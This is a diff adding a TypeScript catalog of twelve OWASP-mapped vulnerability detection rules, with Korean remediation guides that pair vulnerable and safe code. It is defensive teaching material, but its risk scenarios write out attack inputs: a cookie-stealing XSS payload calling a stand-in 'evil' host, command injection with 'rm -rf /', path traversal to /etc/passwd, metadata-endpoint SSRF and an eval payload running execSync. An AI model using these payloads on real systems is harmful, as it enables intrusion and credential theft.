@@ -1,0 +1,391 @@
+/**
+ * 탐지 규칙 카탈로그 (12종, OWASP Top 10 2021 매핑).
+ * 규칙은 런타임에 바뀌지 않으므로 DB 테이블 대신 코드 상수로 관리한다.
+ */
+import type { Language } from './languages.js';
+
+export type Severity = 'CRITICAL' | 'HIGH' | 'MEDIUM' | 'LOW';
+export const SEVERITIES: readonly Severity[] = ['CRITICAL', 'HIGH', 'MEDIUM', 'LOW'];
+export const SEVERITY_RANK: Record<Severity, number> = { CRITICAL: 0, HIGH: 1, MEDIUM: 2, LOW: 3 };
+
+export type RuleCode =
+  | 'VS-SQLI'
+  | 'VS-CMDI'
+  | 'VS-XSS'
+  | 'VS-SECRET'
+  | 'VS-PATH'
+  | 'VS-SSRF'
+  | 'VS-CRYPTO'
+  | 'VS-DESER'
+  | 'VS-CORS'
+  | 'VS-JWT'
+  | 'VS-REDIRECT'
+  | 'VS-EVAL';
+
+export type OwaspCategory = 'A01' | 'A02' | 'A03' | 'A04' | 'A05' | 'A06' | 'A07' | 'A08' | 'A09' | 'A10';
+
+export const OWASP_NAMES: Record<OwaspCategory, string> = {
+  A01: 'Broken Access Control',
+  A02: 'Cryptographic Failures',
+  A03: 'Injection',
+  A04: 'Insecure Design',
+  A05: 'Security Misconfiguration',
+  A06: 'Vulnerable and Outdated Components',
+  A07: 'Identification and Authentication Failures',
+  A08: 'Software and Data Integrity Failures',
+  A09: 'Security Logging and Monitoring Failures',
+  A10: 'Server-Side Request Forgery',
+};
+
+export interface Rule {
+  code: RuleCode;
+  name: string;
+  owasp: OwaspCategory;
+  cwe: string;
+  severity: Severity;
+  languages: readonly Language[];
+  description: string;
+  guideMd: string;
+}
+
+const JS_TS: readonly Language[] = ['javascript', 'typescript'];
+
+export const RULES: readonly Rule[] = [
+  {
+    code: 'VS-SQLI',
+    name: 'SQL Injection',
+    owasp: 'A03',
+    cwe: 'CWE-89',
+    severity: 'CRITICAL',
+    languages: JS_TS,
+    description:
+      '사용자 입력이 문자열 결합으로 SQL 문에 들어가면 공격자가 쿼리 구조를 바꿔 데이터를 탈취·변조할 수 있습니다.',
+    guideMd: `## 위험 시나리오
+\`?id=1 OR 1=1\` 같은 입력으로 WHERE 조건을 무력화하거나, \`; DROP TABLE users\` 로 데이터를 삭제합니다.
+
+## 취약한 코드
+\`\`\`js
+const rows = await db.query("SELECT * FROM users WHERE id = " + req.query.id);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const rows = await db.query('SELECT * FROM users WHERE id = $1', [req.query.id]);
+\`\`\`
+
+## 체크리스트
+- 값은 항상 바인딩 파라미터(\`$1\`, \`?\`)로 전달한다.
+- ORM의 \`$queryRawUnsafe\`, \`whereRaw\` 대신 태그드 템플릿(\`$queryRaw\`)·쿼리 빌더를 쓴다.
+- 정렬 컬럼처럼 바인딩이 불가능한 부분은 허용 목록(allowlist)으로 검증한다.`,
+  },
+  {
+    code: 'VS-CMDI',
+    name: 'OS Command Injection',
+    owasp: 'A03',
+    cwe: 'CWE-78',
+    severity: 'CRITICAL',
+    languages: JS_TS,
+    description: '셸을 거치는 명령 실행(exec 등)에 외부 입력이 섞이면 공격자가 임의 명령을 실행할 수 있습니다.',
+    guideMd: `## 위험 시나리오
+\`file=a.txt; rm -rf /\` 처럼 셸 메타문자로 추가 명령을 붙입니다.
+
+## 취약한 코드
+\`\`\`js
+exec(\`convert \${req.query.file} out.png\`);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+execFile('convert', [path.basename(req.query.file), 'out.png']);
+\`\`\`
+
+## 체크리스트
+- \`exec\`/\`execSync\` 대신 인자 배열을 받는 \`execFile\`/\`spawn\`(shell: false)을 쓴다.
+- 입력은 허용 목록으로 검증하고, 경로는 \`path.basename\` 등으로 정규화한다.`,
+  },
+  {
+    code: 'VS-XSS',
+    name: 'Cross-Site Scripting',
+    owasp: 'A03',
+    cwe: 'CWE-79',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: '이스케이프하지 않은 입력을 HTML로 출력하면 피해자 브라우저에서 공격 스크립트가 실행됩니다.',
+    guideMd: `## 위험 시나리오
+\`?name=<script>fetch('//evil?c='+document.cookie)</script>\` 로 세션을 탈취합니다.
+
+## 취약한 코드
+\`\`\`js
+res.send(\`<h1>안녕하세요 \${req.query.name}</h1>\`);
+element.innerHTML = userInput;
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+res.send(\`<h1>안녕하세요 \${escapeHtml(req.query.name)}</h1>\`);
+element.textContent = userInput;
+\`\`\`
+
+## 체크리스트
+- 템플릿 엔진의 자동 이스케이프를 끄지 않는다.
+- \`innerHTML\`, \`dangerouslySetInnerHTML\` 대신 \`textContent\`·JSX 바인딩을 쓴다.
+- HTML을 꼭 넣어야 하면 DOMPurify 등으로 정화한다.`,
+  },
+  {
+    code: 'VS-SECRET',
+    name: '하드코딩된 API Key·비밀번호',
+    owasp: 'A07',
+    cwe: 'CWE-798',
+    severity: 'CRITICAL',
+    languages: ['javascript', 'typescript', 'text'],
+    description: '소스코드에 키·비밀번호를 직접 넣으면 저장소 유출만으로 계정과 인프라가 탈취됩니다.',
+    guideMd: `## 위험 시나리오
+공개 저장소·빌드 산출물·로그에 남은 키를 봇이 수 분 안에 수집해 악용합니다.
+
+## 취약한 코드
+\`\`\`js
+const stripe = new Stripe('sk_live_...');
+const DB_PASSWORD = 'admin1234!';
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const stripe = new Stripe(process.env.STRIPE_SECRET_KEY);
+\`\`\`
+
+## 체크리스트
+- 키는 환경 변수·시크릿 매니저(GitHub Secrets 등)로 주입하고 \`.env\` 는 커밋하지 않는다.
+- 이미 커밋된 키는 **즉시 폐기(rotate)** 한다. 히스토리에서 지우는 것만으로는 부족하다.
+- \`.env.example\` 에는 키 이름만 남긴다.`,
+  },
+  {
+    code: 'VS-PATH',
+    name: 'Path Traversal',
+    owasp: 'A01',
+    cwe: 'CWE-22',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: '사용자 입력으로 파일 경로를 만들면 ../ 로 허용 범위 밖의 파일을 읽거나 덮어쓸 수 있습니다.',
+    guideMd: `## 위험 시나리오
+\`?file=../../etc/passwd\` 로 서버의 임의 파일을 읽습니다.
+
+## 취약한 코드
+\`\`\`js
+res.sendFile(path.join(__dirname, 'uploads', req.query.file));
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const base = path.resolve(__dirname, 'uploads');
+const target = path.resolve(base, path.basename(req.query.file));
+if (!target.startsWith(base + path.sep)) return res.sendStatus(400);
+res.sendFile(target);
+\`\`\`
+
+## 체크리스트
+- \`path.basename\` 또는 resolve 후 기준 디렉터리 접두어 검사를 한다.
+- \`res.sendFile(name, { root })\` 처럼 루트를 고정하는 옵션을 쓴다.`,
+  },
+  {
+    code: 'VS-SSRF',
+    name: 'Server-Side Request Forgery',
+    owasp: 'A10',
+    cwe: 'CWE-918',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: '사용자가 준 URL로 서버가 요청을 보내면 내부망·클라우드 메타데이터에 접근할 수 있습니다.',
+    guideMd: `## 위험 시나리오
+\`?url=http://169.254.169.254/latest/meta-data/\` 로 클라우드 자격 증명을 읽습니다.
+
+## 취약한 코드
+\`\`\`js
+const r = await fetch(req.query.url);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const ALLOWED_HOSTS = new Set(['api.example.com']);
+const url = new URL(req.query.url);
+if (url.protocol !== 'https:' || !ALLOWED_HOSTS.has(url.hostname)) return res.sendStatus(400);
+const r = await fetch(url, { redirect: 'error' });
+\`\`\`
+
+## 체크리스트
+- 호스트 허용 목록을 쓰고, 사설·링크로컬 IP로 해석되는 주소는 막는다.
+- 리다이렉트 추적을 끄거나 매 단계 다시 검증한다.`,
+  },
+  {
+    code: 'VS-CRYPTO',
+    name: '취약한 해시·암호 (MD5, SHA-1 등)',
+    owasp: 'A02',
+    cwe: 'CWE-327',
+    severity: 'MEDIUM',
+    languages: JS_TS,
+    description: 'MD5·SHA-1·DES·RC4·ECB 모드는 충돌·복호화 공격에 취약해 보안 목적에 쓰면 안 됩니다.',
+    guideMd: `## 위험 시나리오
+MD5로 해시한 비밀번호는 GPU로 초당 수십억 번 대입해 복원됩니다.
+
+## 취약한 코드
+\`\`\`js
+const hash = crypto.createHash('md5').update(password).digest('hex');
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+// 비밀번호: scrypt/argon2/bcrypt (솔트 + 높은 비용)
+const hash = crypto.scryptSync(password, salt, 64);
+// 무결성 확인: SHA-256 이상
+const digest = crypto.createHash('sha256').update(data).digest('hex');
+\`\`\`
+
+## 체크리스트
+- 비밀번호는 전용 KDF(argon2id, scrypt, bcrypt)로 저장한다.
+- 대칭 암호는 AES-256-GCM 처럼 인증 암호화 모드를 쓴다.`,
+  },
+  {
+    code: 'VS-DESER',
+    name: '안전하지 않은 역직렬화',
+    owasp: 'A08',
+    cwe: 'CWE-502',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: '함수까지 복원하는 직렬화 라이브러리로 외부 데이터를 역직렬화하면 원격 코드 실행으로 이어집니다.',
+    guideMd: `## 위험 시나리오
+node-serialize 의 \`_$$ND_FUNC$$_\` 페이로드로 역직렬화 즉시 명령이 실행됩니다.
+
+## 취약한 코드
+\`\`\`js
+const obj = serialize.unserialize(req.cookies.profile);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const obj = ProfileSchema.parse(JSON.parse(req.cookies.profile)); // 데이터만 복원 + 스키마 검증
+\`\`\`
+
+## 체크리스트
+- 데이터 교환은 JSON 으로 하고 스키마(zod 등)로 검증한다.
+- YAML 은 안전 스키마(js-yaml v4 의 \`load\`)만 쓰고 \`unsafeLoad\` 는 금지한다.`,
+  },
+  {
+    code: 'VS-CORS',
+    name: '모든 출처 허용 CORS 설정',
+    owasp: 'A05',
+    cwe: 'CWE-942',
+    severity: 'MEDIUM',
+    languages: JS_TS,
+    description:
+      'Access-Control-Allow-Origin 을 * 로 열거나 요청 Origin 을 그대로 반사하면 다른 사이트가 API 응답을 읽을 수 있습니다.',
+    guideMd: `## 위험 시나리오
+악성 사이트가 로그인한 사용자의 브라우저로 API를 호출해 개인정보를 읽어 갑니다.
+
+## 취약한 코드
+\`\`\`js
+app.use(cors());                                  // origin: *
+app.use(cors({ origin: true, credentials: true })); // 모든 Origin 반사 + 쿠키
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+app.use(cors({ origin: ['https://app.example.com'], credentials: true }));
+\`\`\`
+
+## 체크리스트
+- 허용할 출처를 명시적 목록으로 관리한다.
+- 쿠키 인증(credentials)과 와일드카드·반사를 함께 쓰지 않는다.`,
+  },
+  {
+    code: 'VS-JWT',
+    name: 'JWT 서명 미검증·none 알고리즘 허용',
+    owasp: 'A07',
+    cwe: 'CWE-347',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: '서명 검증 없이 JWT 를 해석하거나 none 알고리즘을 허용하면 누구나 토큰을 위조할 수 있습니다.',
+    guideMd: `## 위험 시나리오
+\`{"alg":"none"}\` 헤더로 서명 없는 관리자 토큰을 만들어 인증을 우회합니다.
+
+## 취약한 코드
+\`\`\`js
+const user = jwt.decode(token);                       // 서명 검증 없음
+jwt.verify(token, key, { algorithms: ['none', 'HS256'] });
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const user = jwt.verify(token, process.env.JWT_SECRET, { algorithms: ['HS256'] });
+\`\`\`
+
+## 체크리스트
+- 인증에는 항상 \`verify\` 를 쓰고 허용 알고리즘을 명시한다.
+- \`ignoreExpiration\` 은 끄지 않는다.`,
+  },
+  {
+    code: 'VS-REDIRECT',
+    name: 'Open Redirect',
+    owasp: 'A01',
+    cwe: 'CWE-601',
+    severity: 'MEDIUM',
+    languages: JS_TS,
+    description: '검증하지 않은 URL 로 리다이렉트하면 피싱 사이트로 사용자를 보내는 데 악용됩니다.',
+    guideMd: `## 위험 시나리오
+\`/login?next=https://evil.example\` 링크로 로그인 직후 피싱 페이지로 보냅니다.
+
+## 취약한 코드
+\`\`\`js
+res.redirect(req.query.next);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const next = String(req.query.next ?? '/');
+res.redirect(next.startsWith('/') && !next.startsWith('//') ? next : '/');
+\`\`\`
+
+## 체크리스트
+- 같은 사이트 상대 경로만 허용하거나 목적지 허용 목록을 쓴다.
+- \`//evil.com\`, \`/\\evil.com\` 처럼 프로토콜 상대 URL 도 막는다.`,
+  },
+  {
+    code: 'VS-EVAL',
+    name: 'eval 등 동적 코드 실행',
+    owasp: 'A03',
+    cwe: 'CWE-95',
+    severity: 'HIGH',
+    languages: JS_TS,
+    description: 'eval·new Function·vm 으로 동적 문자열을 실행하면 입력이 코드로 해석되어 임의 코드 실행이 가능합니다.',
+    guideMd: `## 위험 시나리오
+\`?expr=require('child_process').execSync('id')\` 로 서버에서 명령을 실행합니다.
+
+## 취약한 코드
+\`\`\`js
+const result = eval(req.body.expression);
+\`\`\`
+
+## 안전한 코드
+\`\`\`js
+const data = JSON.parse(req.body.json);           // 데이터는 JSON.parse
+const result = evaluate(req.body.expression);     // 수식은 전용 파서(mathjs 등)
+\`\`\`
+
+## 체크리스트
+- \`eval\`, \`new Function\`, 문자열 \`setTimeout\` 을 쓰지 않는다.
+- \`vm\` 모듈은 보안 경계가 아니므로 신뢰할 수 없는 코드를 실행하지 않는다.`,
+  },
+];
+
+const RULES_BY_CODE = new Map<string, Rule>(RULES.map((rule) => [rule.code, rule]));
+
+export function findRule(code: string): Rule | undefined {
+  return RULES_BY_CODE.get(code);
+}
+
+export function getRule(code: RuleCode): Rule {
+  const rule = RULES_BY_CODE.get(code);
+  if (!rule) throw new Error(`알 수 없는 규칙: ${code}`);
+  return rule;
+}
+
+export function ruleCodesForOwasp(owasp: string): RuleCode[] {
+  return RULES.filter((r) => r.owasp === owasp).map((r) => r.code);
+}
